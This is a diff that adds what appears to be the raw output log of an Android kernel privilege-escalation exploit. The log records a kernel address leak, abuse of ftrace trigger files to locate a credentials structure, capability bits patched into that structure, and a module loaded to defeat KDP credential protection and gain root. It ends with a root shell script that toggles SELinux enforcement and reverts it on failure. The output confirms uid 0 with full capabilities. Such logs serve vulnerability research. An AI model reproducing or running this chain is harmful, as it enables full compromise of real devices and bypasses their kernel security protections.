@@ -1,0 +1,73 @@
+[+] worker.func(CFI thunk) = 0xffffffc01186bc94
+[+] slide = 0xa8000
+[+] cred trace site low21 = 0x1d8d74 / 0x1d8c40
+[+] path /sys/kernel/tracing/events/kmem/rss_stat/trigger
+[+] path /sys/kernel/tracing/per_cpu/cpu0/trace_pipe_raw
+[+] path /sys/kernel/tracing/tracing_on
+[+] stalled victim pid=26910 etid=26911
+[+] exec stalled in de_thread (leader at PTRACE_EVENT_EXIT)
+[t] type=233 site=0xffffffc0103d8d74 req=0xa8 ptr=0xffffff801f7d2780
+[*] trace: pidhit=22 typehit=22 reqhit=1 sitehit=1 ptrs=1
+[*]   cand 1 = 0xffffff801f7d2780 (count=1)
+[+] bprm->cred (normal, writable) = 0xffffff801f7d2780
+[+] cap-only patch: fixed words at +0x36/+0x3a/+0x3e (no id writes)
+[*] fixed @ 0xffffff801f7d27b6 try 1: sw=1 nv=1
+[*] fixed @ 0xffffff801f7d27ba try 1: sw=1 nv=1
+[*] fixed @ 0xffffff801f7d27be try 1: sw=1 nv=1
+[+] caps planted in bprm->cred (identity untouched)
+[+] child hello (exec completed)
+[+] child uid=2000 euid=2000 gid=2000 egid=2000
+[+] child caps: CapInh:	0000000000000000 CapPrm:	0005000000000000 CapEff:	0005000e0005000e CapBnd:	000000000000000e CapAmb:	0000000000000000 
+[+] child uid=2000 euid=2000 CapEff=0x5000e0005000e
+[+] kdp params: prepare_ro_creds_addr=0xffffffc010ffb630 kdp_assign_pgd_addr=0xffffffc010ffbc28 put_cred_addr=0xffffffc010ffb380 get_task_creds_addr=0xffffffc0108643f4 set_task_creds_addr=0xffffffc010864588 real_cred_off=0x800 cred_off=0x808
+[+] child finit_module(/data/local/tmp/mod_kdp_root10.ko): ret=0 errno=0 (Success) in_proc_modules=1
+[*] diag: modules_disabled=0 seccomp=0 delete_nonexistent: ret=-1 errno=2 (No such file or directory) chroot(/): ret=0 errno=0 (Success)
+[*] diag: cmdline=cgroup_disable=pressure log_buf_len=256K rcupdate.rcu_expedited=1 rcu_nocbs=0-7 kpti=off console=null androidboot.hardware=qcom androidboot.memcg=1 lpm_levels.sleep_disabled=1 video=vfb:640x400,bpp=32,memsize=3072000 msm_rtb.filter=0x237 service_locator.e
+[+] /proc/modules: mod_kdp_root10 24576 0 - Live 0x0000000000000000 (O)
+[+] after mod: child uid=0 euid=0 CapEff=0x3fffffffff
+[+] after mod: child caps: CapInh:	0000000000000000 CapPrm:	0000003fffffffff CapEff:	0000003fffffffff CapBnd:	0000003fffffffff CapAmb:	0000000000000000 
+[+] executing root shell (echo "=== PHASE 1: initial (Permissive) ==="
+id
+getenforce
+sed -n '/^Uid:/p;/^Gid:/p;/^Cap/p' /proc/self/status
+echo "attr=$(cat /proc/self/attr/current)"
+echo "=== PHASE 2: setenforce 1 ==="
+echo 1 > /sys/fs/selinux/enforce
+echo "setenforce_rc=$?"
+getenforce
+id
+echo "id_rc=$?"
+sed -n '/^Uid:/p;/^Gid:/p;/^Cap/p' /proc/self/status
+echo "status_rc=$?"
+ls -la /data/local/tmp/
+echo "ls_rc=$?"
+cat /proc/self/attr/current
+echo "attr_rc=$?"
+cat /data/local/tmp/s9_cmds2.sh >/dev/null
+echo "read_shell_data_rc=$?"
+sc=0
+[ "$(id -u 2>/dev/null)" = "0" ] || sc=1
+[ "$(getenforce 2>/dev/null)" = "Enforcing" ] || sc=1
+ls /data/local/tmp >/dev/null 2>&1 || sc=1
+cat /proc/self/status >/dev/null 2>&1 || sc=1
+cat /proc/self/attr/current >/dev/null 2>&1 || sc=1
+echo "ROOT_OK_ON_ENFORCING=$((1-sc))"
+if [ "$sc" != "0" ]; then
+  echo 0 > /sys/fs/selinux/enforce
+  echo "revert_rc=$?"
+  echo "final_getenforce=$(getenforce)"
+fi
+echo DONE)
+=== PHASE 1: initial (Permissive) ===
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+Permissive
+Uid:	0	0	0	0
+Gid:	0	0	0	0
+CapInh:	0000000000000000
+CapPrm:	0000003fffffffff
+CapEff:	0000003fffffffff
+CapBnd:	0000003fffffffff
+CapAmb:	0000000000000000
+attr=u:r:kernel:s0
+=== PHASE 2: setenforce 1 ===
+[+] shell exit status=1
